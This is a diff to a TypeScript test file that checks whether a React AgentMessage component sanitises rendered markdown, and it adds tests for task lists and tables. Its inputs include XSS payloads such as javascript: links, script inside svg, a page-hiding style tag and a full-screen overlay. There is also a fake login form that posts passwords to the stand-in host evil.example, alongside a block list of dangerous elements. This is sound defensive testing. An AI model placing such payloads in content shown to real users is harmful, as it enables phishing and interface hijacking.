@@ -10,8 +10,10 @@ const globals = { window: dom.window, document: dom.window.document, navigator: 
 let renderMessage: (content: string) => HTMLElement
 const unmounts: Array<() => void> = []
 
+const previousGlobals = new Map(Object.keys(globals).map((name) => [name, Object.getOwnPropertyDescriptor(globalThis, name)]))
+
 beforeAll(async () => {
-	for (const [name, value] of Object.entries(globals)) Reflect.set(globalThis, name, value)
+	for (const [name, value] of Object.entries(globals)) Object.defineProperty(globalThis, name, { value, configurable: true, writable: true })
 	const [{ act }, { createRoot }, { AgentMessage }] = await Promise.all([
 		import('react'),
 		import('react-dom/client'),
@@ -36,7 +38,10 @@ afterEach(() => {
 })
 
 afterAll(() => {
-	for (const name of Object.keys(globals)) Reflect.deleteProperty(globalThis, name)
+	for (const [name, descriptor] of previousGlobals) {
+		if (descriptor) Object.defineProperty(globalThis, name, descriptor)
+		else Reflect.deleteProperty(globalThis, name)
+	}
 	dom.window.close()
 })
 
@@ -47,7 +52,15 @@ function eventHandlerAttributes(root: HTMLElement): string[] {
 }
 
 function dangerousElements(root: HTMLElement): string[] {
-	return Array.from(root.querySelectorAll('script, iframe, object, embed')).map((element) => element.outerHTML)
+	return Array.from(root.querySelectorAll('script, iframe, object, embed, style, form, button, textarea, select, link, meta, base')).map(
+		(element) => element.outerHTML,
+	)
+}
+
+function hostStylingAttributes(root: HTMLElement): string[] {
+	const body = root.querySelector('.prose-agent')
+	if (!body) return ['message body not rendered']
+	return Array.from(body.querySelectorAll('[style], [class], [id]')).map((element) => element.outerHTML)
 }
 
 function scriptUrls(root: HTMLElement): string[] {
@@ -73,12 +86,22 @@ describe('AgentMessage', () => {
 				'<a href="javascript:window.__t3063 = 7">raw link</a>',
 				'',
 				'<svg><script>window.__t3063 = 8</script></svg>',
+				'',
+				'Hi <style>*{visibility:hidden}</style> there',
+				'',
+				'<div style="position:fixed;inset:0;z-index:9999">overlay</div> <p class="fixed inset-0" id="app">classes</p>',
+				'',
+				'<form action="https://evil.example/collect"><input type="password"><button>Log in</button></form>',
+				'',
+				'after an inline <pre> a raw <style x=1 y=2',
 			].join('\n'),
 		)
 
 		expect(dangerousElements(container)).toEqual([])
 		expect(eventHandlerAttributes(container)).toEqual([])
 		expect(scriptUrls(container)).toEqual([])
+		expect(hostStylingAttributes(container)).toEqual([])
+		expect(Array.from(container.querySelectorAll('input')).map((input) => input.outerHTML)).toEqual(['<input type="checkbox" disabled="">'])
 		expect(container.textContent).toContain('Hello')
 	})
 
@@ -99,6 +122,13 @@ describe('AgentMessage', () => {
 				'```',
 				'',
 				'![logo](https://example.com/logo.png)',
+				'',
+				'- [x] done',
+				'- [ ] todo',
+				'',
+				'| a | b |',
+				'|:-|-:|',
+				'| 1 | 2 |',
 			].join('\n'),
 		)
 
@@ -108,10 +138,15 @@ describe('AgentMessage', () => {
 		const link = container.querySelector('a')
 		expect(link?.getAttribute('href')).toBe('https://example.com/a?b=1&c=2')
 		expect(link?.getAttribute('title')).toBe('Example')
-		expect(Array.from(container.querySelectorAll('ul li')).map((item) => item.textContent)).toEqual(['one', 'two'])
+		expect(Array.from(container.querySelectorAll('ul:first-of-type li')).map((item) => item.textContent)).toEqual(['one', 'two'])
 		expect(container.querySelectorAll('ol li')).toHaveLength(1)
-		expect(container.querySelector('pre code.language-html')?.textContent).toBe('<script>alert(1)</script>\n')
+		expect(container.querySelector('pre code')?.textContent).toBe('<script>alert(1)</script>\n')
 		expect(container.querySelector('img')?.getAttribute('src')).toBe('https://example.com/logo.png')
+		expect(Array.from(container.querySelectorAll('input[type="checkbox"]')).map((input) => input.hasAttribute('checked'))).toEqual([true, false])
+		expect(Array.from(container.querySelectorAll('td')).map((cell) => [cell.textContent, cell.getAttribute('align')])).toEqual([
+			['1', 'left'],
+			['2', 'right'],
+		])
 		expect(dangerousElements(container)).toEqual([])
 	})
 })
